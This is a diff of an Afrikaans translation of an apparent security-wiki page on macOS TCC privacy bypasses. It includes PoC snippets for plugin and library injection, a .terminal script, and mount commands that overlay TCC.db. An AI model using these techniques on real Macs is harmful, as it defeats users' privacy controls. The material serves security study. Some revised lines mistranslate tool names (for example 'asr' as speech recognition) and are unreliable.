+> Twee dinge beperk dit. Eerstens word **`DYLD_*`-veranderlikes geïgnoreer vir binaries met ’n verharde looptydomgewing** tensy die toepassing die [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)-toestemming insluit ("’n Booleaanse waarde wat aandui of die toepassing deur dinamiese skakelaaromgewingsveranderlikes beïnvloed kan word, wat jy kan gebruik om kode in jou toepassing se proses in te spuit") — sien ook [Notarization: the hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/). Tweedens verwyder Apple individuele raamwerk-ontfoutingsveranderlikes sodra dit aangemeld word, so ’n veranderlike wat in een macOS-vrystelling gewerk het, is dikwels in die volgende een weg. As ’n toepassing stilweg weier om te begin nadat jy een gestel het, beskou daardie veranderlike as reeds gefiltreer.<sup>[[7]](#references)[[8]](#references)</sup>
 
-Kyk na [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) vir die ekwivalente truuk met linker-veranderlikes.
+Kyk na [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) vir die ooreenstemmende truuk met skakelaarveranderlikes.
 
-### Apple Remote Desktop
+### <span class="translation-source-anchor" id="apple-remote-desktop"></span>Apple-afstandwerkskerm
 
-As root kon jy hierdie diens aktiveer, waarna die **ARD-agent volle skyftoegang sal hê**. ’n Gebruiker kan dit dan misbruik om die agent ’n nuwe **TCC-gebruikersdatabasis** te laat kopieer.
+As root kon jy hierdie diens aktiveer, en die **ARD-agent sal volle skyftoegang hê** , wat ’n gebruiker dan kan misbruik om dit ’n nuwe **TCC-gebruikersdatabasis** te laat kopieer.
 
-## Via **NFSHomeDirectory**
+## <span class="translation-source-anchor" id="by-nfshomedirectory"></span>Via **NFSHomeDirectory**
 
-TCC gebruik ’n databasis in die gebruiker se HOME-gids om toegang tot hulpbronne wat spesifiek vir die gebruiker is, te beheer by **$HOME/Library/Application Support/com.apple.TCC/TCC.db**.\
-As die gebruiker dus daarin slaag om TCC te herbegin met ’n $HOME-omgewingsveranderlike wat na ’n **ander gids** wys, kan die gebruiker ’n nuwe TCC-databasis in **/Library/Application Support/com.apple.TCC/TCC.db** skep en TCC flous om enige TCC-permissie aan enige app toe te ken.
+TCC gebruik ’n databasis in die gebruiker se TUIS-vouer om toegang tot hulpbronne wat spesifiek vir die gebruiker is, te beheer by **$HOME/Library/Application Support/com.apple.TCC/TCC.db**.\
+As die gebruiker dus daarin slaag om TCC te herbegin met ’n $HOME-omgewingsveranderlike wat na ’n **ander vouer** wys, kan die gebruiker ’n nuwe TCC-databasis skep by **/Library/Application Support/com.apple.TCC/TCC.db** en TCC mislei om enige TCC-toestemming aan enige toepassing toe te ken.
 
 > [!TIP]
-> Let daarop dat Apple die instelling wat in die gebruiker se profiel gestoor is, in die **`NFSHomeDirectory`**-kenmerk gebruik as die **waarde van `$HOME`**. As jy dus ’n app kompromitteer wat toestemming het om hierdie waarde te wysig (**`kTCCServiceSystemPolicySysAdminFiles`**), kan jy hierdie opsie **weaponize** met ’n TCC-bypass.
+> Let daarop dat Apple die instelling gebruik wat in die gebruiker se profiel in die **`NFSHomeDirectory`** -kenmerk gestoor is vir die **waarde van `$HOME`**; as jy dus ’n toepassing in die gedrang bring wat toestemming het om hierdie waarde te wysig (**`kTCCServiceSystemPolicySysAdminFiles`**), kan jy hierdie opsie met ’n TCC-omseiling **wapenmaak** .
 
 ### [CVE-2020–9934 - TCC](#c19b) <a href="#c19b" id="c19b"></a>
 
-### [CVE-2020-27937 - Directory Utility](#cve-2020-27937-directory-utility-1)
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility"></span>[CVE-2020-27937 - Gidsnutsprogram](#cve-2020-27937-directory-utility-1)
 
 ### CVE-2021-30970 - Powerdir
 
-Die **eerste POC** gebruik [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) en [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) om die gebruiker se **HOME**-gids te wysig.
+Die **eerste POC** gebruik [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) en [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) om die gebruiker se **TUIS** -vouer te wysig.
 
-1. Kry ’n _csreq_-blob vir die teiken-app.
-2. Plaas ’n vals _TCC.db_-lêer met die vereiste toegang en die _csreq_-blob.
+1. Kry ’n _csreq_ -blob vir die teikentoepassing.
+2. Plaas ’n vals _TCC.db_ -lêer met die vereiste toegang en die _csreq_ -blob.
 3. Voer die gebruiker se Directory Services-inskrywing uit met [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/).
 4. Wysig die Directory Services-inskrywing om die gebruiker se tuisgids te verander.
 5. Voer die gewysigde Directory Services-inskrywing in met [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/).
 6. Stop die gebruiker se _tccd_ en herlaai die proses.
 
 Die tweede POC het **`/usr/libexec/configd`** gebruik, wat `com.apple.private.tcc.allow` met die waarde `kTCCServiceSystemPolicySysAdminFiles` gehad het.\
-Dit was moontlik om **`configd`** met die **`-t`**-opsie te laat loop, waarmee ’n aanvaller ’n **pasgemaakte Bundle om te laai** kon spesifiseer. Die exploit **vervang** dus die **`dsexport`**- en **`dsimport`**-metode om die gebruiker se tuisgids te verander met **code injection in `configd`**.
+Dit was moontlik om **`configd`** met die **`-t`** -opsie uit te voer; ’n aanvaller kon ’n **pasgemaakte bundel spesifiseer om te laai**. Die uitbuiting **vervang** dus die **`dsexport`** - en **`dsimport`** -metode om die gebruiker se tuisgids te verander met ’n **`configd`-kode-inspuiting**.
 
 Vir meer inligting, kyk na die [**oorspronklike verslag**](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/).<sup>[[11]](#references)</sup>
 
-## Via process injection
+## <span class="translation-source-anchor" id="by-process-injection"></span>Deur proses-inspuiting
 
-Daar is verskillende tegnieke om code in ’n proses in te spuit en die TCC-regte daarvan te misbruik:
+Daar is verskillende tegnieke om kode in ’n proses in te spuit en die TCC-voorregte daarvan te misbruik:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-Verder is die mees algemene process injection-tegniek wat gevind is om TCC te omseil, via **plugins (load library)**.\
-Plugins is ekstra code, gewoonlik in die vorm van libraries of plist-lêers, wat deur die **hoofapp gelaai word** en binne die konteks daarvan uitgevoer word. As die hoofapp dus toegang tot TCC-beperkte lêers gehad het (via toegeken toestemmings of entitlements), sal die **pasgemaakte code dit ook hê**.
+Die mees algemene proses-inspuiting wat gevind is om TCC te omseil, is boonop via **inproppe (laai biblioteek)**.\
+Inproppe is ekstra kode, gewoonlik in die vorm van biblioteke of plist-lêers, wat deur die **hooftoepassing gelaai** sal word en binne die konteks daarvan uitgevoer sal word. As die hooftoepassing dus toegang tot TCC-beperkte lêers gehad het (via toegekende toestemmings of regte), sal die **pasgemaakte kode dit ook hê**.
 
-### CVE-2020-27937 - Directory Utility
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility-1"></span>CVE-2020-27937 - Gidsnutsprogram
 
-Die toepassing `/System/Library/CoreServices/Applications/Directory Utility.app` het die entitlement **`kTCCServiceSystemPolicySysAdminFiles`** gehad, plugins met die **`.daplug`**-uitbreiding gelaai en **nie die hardened runtime gehad nie**.
+Die toepassing `/System/Library/CoreServices/Applications/Directory Utility.app` het die reg **`kTCCServiceSystemPolicySysAdminFiles`** gehad, het inproppe met die **`.daplug`** -uitbreiding gelaai en **het nie die geharde** looptyd gehad nie.
 
-Om hierdie CVE te weaponize, word **`NFSHomeDirectory`** **verander** (deur die vorige entitlement te misbruik) om **beheer oor die gebruiker se TCC-databasis oor te neem** en TCC te omseil.
+Om hierdie CVE te bewapen, word die **`NFSHomeDirectory`** **verander** (deur die vorige reg te misbruik) om **die gebruiker se TCC-databasis oor te neem** en TCC te omseil.
 
 Vir meer inligting, kyk na die [**oorspronklike verslag**](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/).<sup>[[12]](#references)</sup>
 
 ### CVE-2020-29621 - Coreaudiod
 
-Die binary **`/usr/sbin/coreaudiod`** het die entitlements `com.apple.security.cs.disable-library-validation` en `com.apple.private.tcc.manager` gehad. Die eerste **laat code injection toe**, en die tweede gee dit toegang om **TCC te bestuur**.
+Die binêre lêer **`/usr/sbin/coreaudiod`** het die regte `com.apple.security.cs.disable-library-validation` en `com.apple.private.tcc.manager` gehad. Die eerste een het **kode-inspuiting toegelaat** en die tweede een het dit toegang gegee om **TCC te bestuur**.
 
-Hierdie binary kon **third-party plug-ins** vanaf die gids `/Library/Audio/Plug-Ins/HAL` laai. Dit was dus moontlik om ’n plugin te **laai en die TCC-permissies te misbruik** met hierdie PoC:<sup>[[13]](#references)</sup>
+Hierdie binêre lêer kon **derdeparty-inproppe** uit die vouer `/Library/Audio/Plug-Ins/HAL` laai. Dit was dus moontlik om ’n inprop te **laai en die TCC-toestemmings te misbruik** met hierdie PoC:<sup>[[13]](#references)</sup>
 
 ```objectivec
 #import <Foundation/Foundation.h>
@@ -326,17 +326,17 @@ __attribute__((constructor)) static void constructor(int argc, const char **argv
 
 Vir meer inligting, kyk na die [**oorspronklike verslag**](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/).<sup>[[13]](#references)</sup>
 
-### Device Abstraction Layer (DAL) Plug-Ins
+### <span class="translation-source-anchor" id="device-abstraction-layer-dal-plug-ins"></span>Inproppe vir die Device Abstraction Layer (DAL)
 
-Stelseltoepassings wat kamerastrome via Core Media I/O oopmaak (toepassings met **`kTCCServiceCamera`**), laai hierdie inproppe in die proses. Hulle is in `/Library/CoreMediaIO/Plug-Ins/DAL` geleë (nie deur SIP beperk nie).
+Stelseltoepassings wat kamerastrome via Core Media I/O oopmaak (toepassings met **`kTCCServiceCamera`**) laai **hierdie inproppe binne die proses** vanaf `/Library/CoreMediaIO/Plug-Ins/DAL` (nie deur SIP beperk nie).
 
-Dit is genoeg om ’n biblioteek met die algemene **constructor** daar te stoor om **code** in te spuit.
+Om bloot ’n biblioteek met die algemene **konstruktor** daar te stoor, sal werk om **kode in te spuit**.
 
 Verskeie Apple-toepassings was hiervoor kwesbaar.
 
 ### Firefox
 
-Die Firefox-toepassing het die `com.apple.security.cs.disable-library-validation`- en `com.apple.security.cs.allow-dyld-environment-variables`-entitlements gehad:<sup>[[14]](#references)</sup>
+Die Firefox-toepassing het die regte `com.apple.security.cs.disable-library-validation` en `com.apple.security.cs.allow-dyld-environment-variables` gehad:<sup>[[14]](#references)</sup>
 
 ```xml
 codesign -d --entitlements :- /Applications/Firefox.app
@@ -364,17 +364,17 @@ Executable=/Applications/Firefox.app/Contents/MacOS/firefox
 </plist>
 ```
 
-Vir meer inligting oor hoe om dit maklik uit te buit, [**kyk na die oorspronklike verslag**](https://wojciechregula.blog/post/how-to-rob-a-firefox/).<sup>[[14]](#references)</sup>
+Vir meer inligting oor hoe om dit maklik te ontgin, [**kyk na die oorspronklike verslag**](https://wojciechregula.blog/post/how-to-rob-a-firefox/).<sup>[[14]](#references)</sup>
 
 ### CVE-2020-10006
 
-Die binêre lêer `/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` het die entitlements **`com.apple.private.tcc.allow`** en **`com.apple.security.get-task-allow`** gehad, wat toegelaat het dat kode binne die proses ingespuit word en die TCC-voorregte gebruik word.
+Die binêre lêer `/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` het die regte **`com.apple.private.tcc.allow`** en **`com.apple.security.get-task-allow`** gehad, wat dit moontlik gemaak het om kode in die proses in te spuit en die TCC-voorregte te gebruik.
 
 ### CVE-2023-26818 - Telegram
 
-Telegram het die entitlements **`com.apple.security.cs.allow-dyld-environment-variables`** en **`com.apple.security.cs.disable-library-validation`** gehad, dus was dit moontlik om dit te misbruik om **toegang tot sy toestemmings te verkry**, soos om met die kamera op te neem. Jy kan [**die payload in die writeup vind**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/).<sup>[[15]](#references)</sup>
+Telegram het die toestemmings **`com.apple.security.cs.allow-dyld-environment-variables`** en **`com.apple.security.cs.disable-library-validation`** gehad, daarom was dit moontlik om dit te misbruik om **toegang tot sy toestemmings te verkry** , soos om met die kamera op te neem. Jy kan [**die loonvrag in die uiteensetting vind**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/).<sup>[[15]](#references)</sup>
 
-Let op hoe ’n **custom plist** geskep is om ’n library in te spuit deur die omgewingsveranderlike te gebruik om die library te laai, en hoe **`launchctl`** gebruik is om dit te begin:<sup>[[15]](#references)</sup>
+Let daarop dat ’n **pasgemaakte plist** geskep is om hierdie biblioteek in te spuit deur die omgewingsveranderlike te gebruik om ’n biblioteek te laai, en **`launchctl`** is gebruik om dit te begin:<sup>[[15]](#references)</sup>
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -406,15 +406,15 @@ Let op hoe ’n **custom plist** geskep is om ’n library in te spuit deur die 
 launchctl load com.telegram.launcher.plist
 ```
 
-## Deur `open`-aanroepe
+## <span class="translation-source-anchor" id="by-open-invocations"></span>By oop aanroepe
 
-Dit is moontlik om **`open`** aan te roep selfs wanneer jy in ’n sandbox is.
+Dit is moontlik om **`open`** aan te roep selfs wanneer dit in ’n sandbox is
 
-### Terminal-skripte
+### <span class="translation-source-anchor" id="terminal-scripts"></span>Terminal-skripte
 
-Dit is redelik algemeen om Terminal **Full Disk Access (FDA)** te gee, ten minste op rekenaars wat deur tegniese mense gebruik word. Dit is ook moontlik om **`.terminal`**-skripte daarmee uit te voer.
+Dit is redelik algemeen om Terminal **Volledige skyftoegang (FDA)** te gee, ten minste op rekenaars wat deur tegniese mense gebruik word. Dit is ook moontlik om **`.terminal`** -skripte daarmee aan te roep.
 
-**`.terminal`**-skripte is plist-lêers soos hierdie, met die opdrag wat uitgevoer moet word in die **`CommandString`**-sleutel:
+**`.terminal`** -skripte is plist-lêers soos hierdie een, met die opdrag wat uitgevoer moet word in die **`CommandString`** -sleutel:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -434,7 +434,7 @@ Dit is redelik algemeen om Terminal **Full Disk Access (FDA)** te gee, ten minst
 </plist>
 ```
 
-'n Toepassing kan 'n terminalskrip op 'n plek soos /tmp skryf en dit met 'n opdrag soos die volgende uitvoer:
+’n Toepassing kan ’n Terminal-skrip op ’n plek soos /tmp skryf en dit met ’n opdrag soos hierdie begin:
 
 ```objectivec
 // Write plist in /tmp/tcc.terminal
@@ -447,12 +447,12 @@ exploit_location]; task.standardOutput = pipe;
 [task launch];
 ```
 
-## Deur te monteer
+## <span class="translation-source-anchor" id="by-mounting"></span>Deur te monteer
 
-### CVE-2020-9771 - mount_apfs TCC bypass and privilege escalation
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC-omseiling en voorregverhoging
 
-**Enige gebruiker** (selfs gebruikers sonder bevoorregte toegang) kan ’n Time Machine-snapshot skep en monteer, en **toegang tot AL die lêers** in daardie snapshot verkry.\
-Die **enigste vereiste voorreg** is dat die gebruikte toepassing (soos `Terminal`) **Full Disk Access** (FDA)-toegang (`kTCCServiceSystemPolicyAllfiles`) het, wat deur ’n admin toegestaan moet word.<sup>[[2]](#references)</sup>
+**Enige gebruiker** (selfs gebruikers sonder voorregte) kan ’n Time Machine-kiekie skep en monteer en **TOEGANG TOT AL die lêers** in daardie kiekie verkry.\
+Die **enigste vereiste voorreg** is dat die gebruikte toepassing (soos `Terminal`) **Volledige skyftoegang** (FDA) (`kTCCServiceSystemPolicyAllfiles`) moet hê; dit moet deur ’n administrateur toegestaan word.<sup>[[2]](#references)</sup>
 
 ```bash
 # Create snapshot
@@ -474,11 +474,11 @@ mkdir /tmp/snap
 ls /tmp/snap/Users/admin_user # This will work
 ```
 
-’n Meer gedetailleerde verduideliking kan [**in die oorspronklike verslag gevind word**](https://theevilbit.github.io/posts/cve_2020_9771/)**.**<sup>[[20]](#references)</sup>
+’n Meer gedetailleerde verduideliking kan [**in die oorspronklike verslag gevind word**](https://theevilbit.github.io/posts/cve_2020_9771/).<sup>[[20]](#references)</sup>
 
-### CVE-2021-1784 & CVE-2021-30808 - Mount oor TCC-lêer
+### <span class="translation-source-anchor" id="cve-2021-1784--cve-2021-30808---mount-over-tcc-file"></span>CVE-2021-1784 en CVE-2021-30808 - Monteer oor TCC-lêer
 
-Selfs al is die TCC DB-lêer beskerm, was dit moontlik om ’n nuwe TCC.db-lêer oor die gids te mount:
+Selfs al is die TCC-databasislêer beskerm, was dit moontlik om **’n nuwe TCC.db-lêer oor die gids te monteer** :
 
 ```bash
 # CVE-2021-1784
@@ -501,56 +501,56 @@ def create_dmg():
     os.system("hdiutil detach /tmp/mnt 1>/dev/null")
 ```
 
-Gaan die **volledige exploit** na in die [**oorspronklike skrywe**](https://theevilbit.github.io/posts/cve-2021-30808/).<sup>[[21]](#references)</sup>
+Kyk na die **volledige uitbuiting** in die [**oorspronklike uiteensetting**](https://theevilbit.github.io/posts/cve-2021-30808/).<sup>[[21]](#references)</sup>
 
 ### CVE-2024-40855
 
-Soos in die [oorspronklike skrywe](https://www.kandji.io/blog/macos-audit-story-part2) verduidelik word, het hierdie CVE `diskarbitrationd` misbruik.<sup>[[16]](#references)</sup>
+Soos in die [oorspronklike uiteensetting](https://www.kandji.io/blog/macos-audit-story-part2) verduidelik word, het hierdie CVE `diskarbitrationd` misbruik.<sup>[[16]](#references)</sup>
 
-Die funksie `DADiskMountWithArgumentsCommon` van die publieke `DiskArbitration`-raamwerk het die sekuriteitskontroles uitgevoer. Dit was egter moontlik om dit te omseil deur `diskarbitrationd` direk aan te roep en dus `../`-elemente in die pad en simboliese skakels te gebruik.
+Die funksie `DADiskMountWithArgumentsCommon` van die openbare `DiskArbitration`-raamwerk het die sekuriteitskontroles uitgevoer. Dit is egter moontlik om dit te omseil deur `diskarbitrationd` direk aan te roep en gevolglik `../`-elemente in die pad en simboliese skakels te gebruik.
 
-Dit het ’n aanvaller toegelaat om arbitrêre mounts op enige plek uit te voer, insluitend oor die TCC-databasis, weens die `com.apple.private.security.storage-exempt.heritable`-entitlement van `diskarbitrationd`.
+Dit het ’n aanvaller toegelaat om arbitrêre monteeraksies op enige plek uit te voer, insluitend oor die TCC-databasis, weens die toestemmingsreg `com.apple.private.security.storage-exempt.heritable` van `diskarbitrationd`.
 
-### asr
+### <span class="translation-source-anchor" id="asr"></span>outomatiese spraakherkenning
 
-Die nutsding **`/usr/sbin/asr`** kon die hele skyf kopieer en dit op ’n ander plek mount, waardeur TCC-beskerming omseil is.
+Die nutsprogram **`/usr/sbin/asr`** kon die hele skyf kopieer en dit op ’n ander plek monteer, en sodoende TCC-beskerming omseil.
 
-### CVE-2022-22655 - Liggingdienste
+### <span class="translation-source-anchor" id="cve-2022-22655---location-services"></span>CVE-2022-22655 - Liggingdienste
 
-Liggingdienste word **nie** soos die ander dienste in ’n TCC-databasis gestoor nie. Hulle word deur `locationd` bestuur, wat sy eie toelaatlys in **`/var/db/locationd/clients.plist`** hou:<sup>[[4]](#references)</sup>
+Liggingdienste word **nie** in ’n TCC-databasis gestoor soos die ander dienste nie. Hulle word bestuur deur `locationd`, wat sy eie toelaatlys in **`/var/db/locationd/clients.plist`** hou:<sup>[[4]](#references)</sup>
 
 ```bash
 # Requires FDA to read
 sudo plutil -p /var/db/locationd/clients.plist | head -40
 ```
 
-Elke inskrywing word geïdentifiseer deur die kliënt (bundle ID of uitvoerbare lêerpad) en bevat velde soos `Authorized`, `BundleId`, `Executable` en `Registered`.<sup>[[4]](#references)</sup>
+Elke inskrywing word volgens die kliënt (bundel-ID of uitvoerbare lêerpad) geïndekseer en bevat velde soos `Authorized`, `BundleId`, `Executable` en `Registered`.<sup>[[4]](#references)</sup>
 
-Die `clients.plist`-lêer self word deur Sandbox/TCC beskerm en kan nie eens as root gewysig word nie — maar die **`/var/db/locationd/`-gids was nie teen montering beskerm nie**. ’n Aanvaller wat as root loop, kon dus ’n skyfbeeld bou wat hul eie `clients.plist` bevat (met hul binêre lêer as `Authorized` gemerk), dit oor die gids monteer en `locationd` herbegin sodat die vervalste toestemmingslys in werking tree.<sup>[[3]](#references)</sup>
+Die `clients.plist`-lêer self word deur Sandbox/TCC beskerm en kan nie eens as root gewysig word nie — maar die **`/var/db/locationd/`-gids was nie teen montering beskerm nie**. ’n Aanvaller wat dus as root werk, kon ’n skyfbeeld skep wat hul eie `clients.plist` bevat (met hul binêre lêer as `Authorized` gemerk), dit oor die gids monteer en `locationd` herbegin sodat die vervalste toelaatlys in werking tree.<sup>[[3]](#references)</sup>
 
 > [!TIP]
-> Dit is dieselfde patroon as die `hdiutil`/`mount` TCC-bypasses hierbo: die *lêer* word beskerm, maar die *gids waarin dit geleë is* nie, dus vervang jy die hele gids eerder as die lêer.
+> Dit is dieselfde patroon as die `hdiutil`/`mount`-TCC-omseilings hierbo: die *lêer* word beskerm, maar nie die *gids waarin dit is nie* ; daarom vervang jy die hele gids in plaas van die lêer.
 
-## Via opstartprogramme
+## <span class="translation-source-anchor" id="by-startup-apps"></span>Via opstartprogramme
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-## Via grep
+## <span class="translation-source-anchor" id="by-grep"></span>Via grep
 
-In verskeie gevalle stoor lêers sensitiewe inligting soos e-posadresse, telefoonnommers, boodskappe... op onbeskermde plekke (wat volgens Apple as ’n kwesbaarheid tel).
+By verskeie geleenthede stoor lêers sensitiewe inligting soos e-posse, telefoonnommers, boodskappe... op onbeskermde plekke (wat volgens Apple as ’n kwesbaarheid tel).
 
 <figure><img src="../../../../../images/image (474).png" alt=""><figcaption></figcaption></figure>
 
-## Synthetic Clicks
+## <span class="translation-source-anchor" id="synthetic-clicks"></span>Gesimuleerde klikke
 
-Dit werk nie meer nie, maar [**dit het in die verlede gewerk**](https://twitter.com/noarfromspace/status/639125916233416704/photo/1)**:**
+Dit werk nie meer nie, maar dit [**het in die verlede gewerk**](https://twitter.com/noarfromspace/status/639125916233416704/photo/1)**:**
 
 <figure><img src="../../../../../images/image (29).png" alt=""><figcaption></figcaption></figure>
 
-Nog ’n manier deur [**CoreGraphics events**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf) te gebruik:<sup>[[17]](#references)</sup>
+Nog ’n manier met [**CoreGraphics-gebeurtenisse**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf):<sup>[[17]](#references)</sup>
 
 <figure><img src="../../../../../images/image (30).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -558,28 +558,28 @@ Nog ’n manier deur [**CoreGraphics events**](https://objectivebythesea.org/v2/
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [CVE-2020–9934: Om die macOS Transparency, Consent, and Control (TCC)-raamwerk te omseil](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
-- [2] [Om macOS TCC-gebruikersprivaatheidsbeskerming per ongeluk en doelbewus te omseil](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
-- [3] [CVE-2022-22655 - Omseiling van TCC Location Services (oorspronklike verslag)](https://theevilbit.github.io/posts/cve-2022-22655/)
-- [4] [Waar in die wêreld is Carmen Sandiego: Misbruik van Location Services op macOS](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
-- [5] [Jamf Threat Labs - CVE-2024-44131: TCC-bypass steel data van iCloud](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
-- [6] [SQLite - `test_sqllog.c` (SQLITE_ENABLE_SQLLOG-omgewingsveranderlikes)](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)
-- [7] [Apple - Toestemming vir DYLD-omgewingsveranderlikes](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
-- [8] [The Eclectic Light Company - Notarisering: die hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
-- [9] [Zero-day TCC-bypass in XCSSET-wanware ontdek](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
+- [1] [CVE-2020–9934: Omseiling van die macOS Transparency, Consent, and Control (TCC)-raamwerk](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
+- [2] [Omseiling van macOS se TCC-gebruikersprivaatheidsbeskerming per ongeluk en doelbewus](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
+- [3] [CVE-2022-22655 - Omseiling van TCC-liggingdienste (oorspronklike verslag)](https://theevilbit.github.io/posts/cve-2022-22655/)
+- [4] [Waar in die wêreld is Carmen Sandiego: Misbruik van liggingdienste op macOS](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
+- [5] [Jamf Threat Labs - CVE-2024-44131: TCC-omseiling steel data uit iCloud](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
+- [6] [SQLite - `test_sqllog.c` (omgewingsveranderlikes vir SQLITE_ENABLE_SQLLOG)](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)
+- [7] [Apple - Toestaan van die DYLD-omgewingsveranderlikesregte](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
+- [8] [The Eclectic Light Company - Notarisering: die versterkte looptydomgewing](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
+- [9] [Nuldag-TCC-omseiling ontdek in XCSSET-wanware](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
 - [10] [OBTS v5.0: "Wat op jou Mac gebeur, bly op Apple se iCloud?!" - Wojciech Regula](https://www.youtube.com/watch?v=_6e2LhmxVc0)
-- [11] [Nuwe macOS-kwesbaarheid, "powerdir," kan tot ongemagtigde toegang tot gebruikersdata lei](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/)
+- [11] [Nuwe macOS-kwesbaarheid, "powerdir", kan tot ongemagtigde toegang tot gebruikersdata lei](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/)
 - [12] [Verander die tuisgids en omseil TCC, oftewel CVE-2020-27937](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)
 - [13] [Speel die musiek en omseil TCC, oftewel CVE-2020-29621](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)
-- [14] [Hoe om ’n (Fire)fox te beroof](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
-- [15] [CVE-2023-26818 - Omseil TCC met Telegram in macOS](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
-- [16] [Kandji - Onthulling van Apple-kwesbaarhede: oudit van diskarbitrationd en storagekitd, Deel 2](https://www.kandji.io/blog/macos-audit-story-part2)
-- [17] [Patrick Wardle - Objective by the Sea v2.0: Synthetic Clicks en CoreGraphics Event Taps](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
-- [18] [breakpointHQ/TCC-ClickJacking - Proof of Concept](https://github.com/breakpointHQ/TCC-ClickJacking)
-- [19] [Stack Overflow - Stel omgewingsveranderlikes op OS X](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686)
-- [20] [theevilbit - CVE-2020-9771: mount_apfs TCC-bypass en voorregte-eskalasie](https://theevilbit.github.io/posts/cve_2020_9771/)
-- [21] [theevilbit - CVE-2021-30808: TCC-bypass deur oor die TCC-databasis te monteer](https://theevilbit.github.io/posts/cve-2021-30808/)
-- [22] [20+ maniere om jou macOS-privaatheidsmeganismes te omseil](https://www.youtube.com/watch?v=W9GxnP8c8FU)
-- [23] [’n Uitklophou teen TCC - 20+ NUWE maniere om jou macOS-privaatheidsmeganismes te omseil](https://www.youtube.com/watch?v=a9hsxPdRxsY)
-- [24] [Van Spotlight tot Apple Intelligence — Misbruik van ’n 0day om die data te steel wat macOS AI aandryf](https://objective-see.org/blog/blog_0x81.html)
+- [14] [Hoe om ’n (Fire)fox te besteel](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
+- [15] [CVE-2023-26818 - Om TCC met Telegram in macOS te omseil](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
+- [16] [Kandji - Blootlegging van Apple-kwesbaarhede: oudit van diskarbitrationd en storagekitd, deel 2](https://www.kandji.io/blog/macos-audit-story-part2)
+- [17] [Patrick Wardle - Objective by the Sea v2.0: sintetiese klikke en CoreGraphics-gebeurtenisonderskeppings](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
+- [18] [breakpointHQ/TCC-ClickJacking - Bewys van konsep](https://github.com/breakpointHQ/TCC-ClickJacking)
+- [19] [Stack Overflow - Stel omgewingsveranderlikes in OS X in](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686)
